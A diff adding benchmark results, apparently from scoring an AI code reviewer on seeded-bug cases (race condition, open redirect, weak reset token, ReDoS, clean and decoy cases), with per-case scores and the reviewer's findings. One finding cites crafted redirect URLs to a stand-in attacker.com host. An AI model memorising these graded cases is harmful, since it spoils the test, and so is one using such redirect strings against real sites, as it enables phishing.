+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 28.137885093688965,
+      "tokens_in": 609,
+      "tokens_out": 1301,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-rename-refactor",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 12.280452489852905,
+      "tokens_in": 545,
+      "tokens_out": 407,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-docs-only",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 6.812792062759399,
+      "tokens_in": 523,
+      "tokens_out": 230,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "binary-search-bound",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 8.440625667572021,
+      "tokens_in": 656,
+      "tokens_out": 563,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The initial hi is set to len(items), but valid indices are 0 to len(items)-1. When the target is larger than all elements, lo and hi both become len(items), mid becomes len(items), and items[mid] raises IndexError.",
+          "suggestion": "Change line 17 to: lo, hi = 0, len(items) - 1",
+          "confidence": 1.0,
+          "trigger": "Calling binary_search([1, 2, 3], 5) or any target larger than all elements in a non-empty list"
+        }
+      ]
+    },
+    {
+      "case_id": "race-check-then-act",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 18.422056436538696,
+      "tokens_in": 748,
+      "tokens_out": 863,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 24,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The check `self.stock[sku] >= qty` and the decrement `self.stock[sku] -= qty` are not atomic. Two threads can both pass the check before either decrements, resulting in negative stock or more items reserved than available.",
+          "suggestion": "Use a threading.Lock to protect the check-and-decrement operation, or use a thread-safe data structure.",
+          "confidence": 0.95,
+          "trigger": "Multiple threads calling reserve() concurrently for the same SKU with quantities that sum to more than available stock (e.g., stock=5, two threads each reserve 3)"
+        }
+      ]
+    },
+    {
+      "case_id": "none-from-callee",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 17.70030665397644,
+      "tokens_in": 606,
+      "tokens_out": 748,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 22,
+          "severity": "high",
+          "category": "bug",
+          "comment": "find_matches returns None when there are no matches (line 18: 'return matches or None'). count_matches then passes this None to len(), which raises TypeError: object of type 'NoneType' has no len().",
+          "suggestion": "Either change find_matches to return an empty list instead of None, or handle the None case in count_matches (e.g., 'return len(find_matches(items, predicate) or [])').",
+          "confidence": 1.0,
+          "trigger": "Calling count_matches(items, predicate) where no item in items satisfies the predicate."
+        }
+      ]
+    },
+    {
+      "case_id": "swallowed-failure",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 19.407803773880005,
+      "tokens_in": 581,
+      "tokens_out": 910,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 21,
+          "severity": "critical",
+          "category": "bug",
+          "comment": "The function catches exceptions and logs them, but then unconditionally returns True. Callers cannot detect insertion failures, leading to silent data loss.",
+          "suggestion": "Return False in the except block, or re-raise the exception after logging. Only return True on successful insert.",
+          "confidence": 0.95,
+          "trigger": "Any situation where db.insert(record) raises an exception (e.g., database connection loss, constraint violation, timeout)."
+        }
+      ]
+    },
+    {
+      "case_id": "open-redirect-prefix",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 34.582584857940674,
+      "tokens_in": 549,
+      "tokens_out": 691,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "security",
+          "comment": "The function uses url.startswith('https://example.com') which matches any URL beginning with that string. This allows attackers to craft URLs that appear to be on example.com but actually point to malicious domains (e.g., example.com.attacker.com). This is a classic open redirect vulnerability that can be used for phishing.",
+          "suggestion": "Parse the URL with urllib.parse.urlparse and validate the hostname exactly matches 'example.com' (or use a proper allowlist of allowed hostnames).",
+          "confidence": 0.95,
+          "trigger": "A URL like 'https://example.com.attacker.com/phish' or 'https://example.com@attacker.com'"
+        }
+      ]
+    },
+    {
+      "case_id": "weak-reset-token",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 16.5461483001709,
+      "tokens_in": 588,
+      "tokens_out": 719,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 21,
+          "severity": "high",
+          "category": "security",
+          "comment": "The function uses random.choice() which is not cryptographically secure. Password reset tokens must be generated using a cryptographically secure random source to prevent account takeover attacks.",
+          "suggestion": "Replace 'import random' with 'import secrets' and use secrets.choice(string.ascii_letters) instead of random.choice(string.ascii_letters).",
+          "confidence": 0.95,
+          "trigger": "An attacker who can observe or predict outputs from Python's random module (e.g., by knowing the seed or observing other random values) can predict or brute-force password reset tokens generated by make_reset_token()."
+        }
+      ]
+    },
+    {
+      "case_id": "dict-mutation",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 21.20138168334961,
+      "tokens_in": 569,
+      "tokens_out": 498,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "bug",
+          "comment": "The function iterates directly over `sessions` (a dict) and calls `del sessions[key]` inside the loop. In Python, modifying a dictionary's size during iteration raises `RuntimeError: dictionary changed size during iteration`. This will crash the service whenever expired sessions exist.",
+          "suggestion": "Iterate over a list of keys instead: `for key in list(sessions):` or collect keys to delete first, then delete them in a second loop.",
+          "confidence": 1.0,
+          "trigger": "Calling remove_expired(sessions, now) with any non-empty sessions dict where at least one session has expired (value < now)."
+        }
+      ]
+    },
+    {
+      "case_id": "naive-datetime",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 55.50740122795105,
+      "tokens_in": 576,
+      "tokens_out": 925,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "high",
+          "category": "bug",
+          "comment": "datetime.now() returns a naive datetime in the system's local time. The parameter name expires_at_utc strongly suggests the input is UTC (likely timezone-aware). Comparing naive local time with UTC is incorrect and crashes on aware inputs.",
+          "suggestion": "Use datetime.now(timezone.utc) to get an aware UTC datetime, or datetime.utcnow() for naive UTC (though utcnow is deprecated in Python 3.12+). Ensure both sides of the comparison are either both aware in UTC or both naive UTC.",
+          "confidence": 0.95,
+          "trigger": "Calling is_expired() with a timezone-aware UTC datetime (e.g., datetime(2024, 1, 1, 12, 0, 0, tzinfo=timezone.utc)) raises TypeError: can't compare naive and aware datetimes. With a naive UTC datetime, it returns wrong results for any system not in UTC timezone."
+        }
+      ]
+    },
+    {
+      "case_id": "late-binding-lambda",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 29.064074754714966,
+      "tokens_in": 581,
+      "tokens_out": 448,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 19,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The lambda captures the variable `name` by reference, not by value. All returned functions will print the last name in the input list because they share the same closure variable that ends up holding the final loop iteration value.",
+          "suggestion": "Use a default argument to capture the current value: `lambda n=name: print('hello', n)`",
+          "confidence": 1.0,
+          "trigger": "Calling make_greeters(['Alice', 'Bob']) and then invoking each returned function"
+        }
+      ]
+    },
+    {
+      "case_id": "redos-slug",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 0,
+      "missed": [
+        "redos-slug:redos@20"
+      ],
+      "latency": 89.99620747566223,
+      "tokens_in": 584,
+      "tokens_out": 1844,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "medium",
+          "category": "bug",
+          "comment": "The function passes `value` directly to `re.match` without checking if it's a string. This raises `TypeError: expected string or bytes-like object` instead of returning `False` for invalid input types.",
+          "suggestion": "Add a type guard at the start: `if not isinstance(value, str): return False`",
+          "confidence": 0.95,
+          "trigger": "Calling `is_valid_slug(None)`, `is_valid_slug(123)`, or any non-string value"
+        }
+      ]
+    },
+    {
+      "case_id": "clean-locked-counter",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 7.8321850299835205,
+      "tokens_in": 642,
+      "tokens_out": 322,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-dynamic-placeholders",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 59.181726932525635,
+      "tokens_in": 613,
+      "tokens_out": 1204,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-subprocess-list",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 17.056673526763916,
+      "tokens_in": 619,
+      "tokens_out": 1104,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-literal-eval",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 91.7746787071228,
+      "tokens_in": 568,
+      "tokens_out": 917,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-reraise",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 66.7989661693573,
+      "tokens_in": 581,
+      "tokens_out": 2643,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "decoy-unchanged-bug",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 15.897482633590698,
+      "tokens_in": 538,
+      "tokens_out": 917,
+      "error": null,
+      "findings": []
+    }
+  ]
+}
